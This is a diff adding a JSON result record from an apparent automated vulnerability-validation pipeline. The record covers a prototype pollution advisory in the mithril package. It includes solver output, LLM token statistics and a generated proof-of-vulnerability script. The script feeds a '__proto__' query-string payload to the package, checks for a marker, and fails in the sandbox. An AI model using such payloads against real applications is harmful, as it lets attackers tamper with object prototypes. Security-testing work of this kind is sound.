@@ -1,0 +1,39 @@
+{
+  "cve_id": "gap_GHSA-c3px-v9c7-m734",
+  "package": "mithril",
+  "dte_duration_s": 0.0,
+  "dte_timed_out": false,
+  "cwe": "CWE-1321",
+  "sigma_count": 5,
+  "pi_count": 0,
+  "delta_count": 13,
+  "delta_preview": [
+    "// Disallow direct prototype pollution",
+    "else if (level === \"__proto__\") break",
+    "// prototype pollution"
+  ],
+  "strategy": "ProtoPollutionStrategy",
+  "z3_sat": true,
+  "z3_model": {
+    "key": "__proto__"
+  },
+  "llm_model": "openai/gpt-oss-120b",
+  "llm_attempts": 1,
+  "llm_latency_ms": 4640,
+  "llm_prompt_tokens": 1214,
+  "llm_completion_tokens": 1921,
+  "llm_total_tokens": 3135,
+  "pov_code": "// Auto-generated PoV skeleton for disp_GHSA-c3px-v9c7-m734 (CWE-1321)\n// Package: mithril\n// Vulnerability: CWE-1321 Prototype Pollution \u2014 missing guard on key '__proto__'\nconst target = require('mithril');\n\n// _payload is pre-built for the '__proto__' attack vector.\n// JSON.parse forces __proto__ to stay as an own property\nconst _target = {};\nconst _payload = JSON.parse('{\"__proto__\": {\"_dt_2ff95d3a\": true}}') ;\n\n// target('a=b&__proto__[_dt_2ff95d3a]=true');\ntry {\n    target('a=b&__proto__[_dt_2ff95d3a]=true');\n} catch (e) {}\n\nif (({})._dt_2ff95d3a === true) {\n    console.log(\"DELTATAINT_TRIGGERED\");\n} else {\n    console.log(\"no_trigger\");\n}",
+  "sandbox_image": "deltapov-sandbox:mithril-1.0.0",
+  "sandbox_exit_code": 1,
+  "sandbox_duration_s": 0.0,
+  "sandbox_timed_out": false,
+  "sandbox_stdout_tail": "",
+  "sandbox_stderr_tail": "ader:1231:19)\n    at require (node:internal/modules/helpers:177:18)\n    at Object.<anonymous> (/tmp/script.js:4:16)\n    at Module._compile (node:internal/modules/cjs/loader:1364:14)\n\nNode.js v18.20.8\n",
+  "success": false,
+  "failure_class": "validation_runtime_error",
+  "reason": "strategy oracle found no marker in output",
+  "run_ts": "2026-07-06T09:56:31Z",
+  "batch_id": "gap-dispatch-20260706",
+  "batch_label": "batch-034"
+}
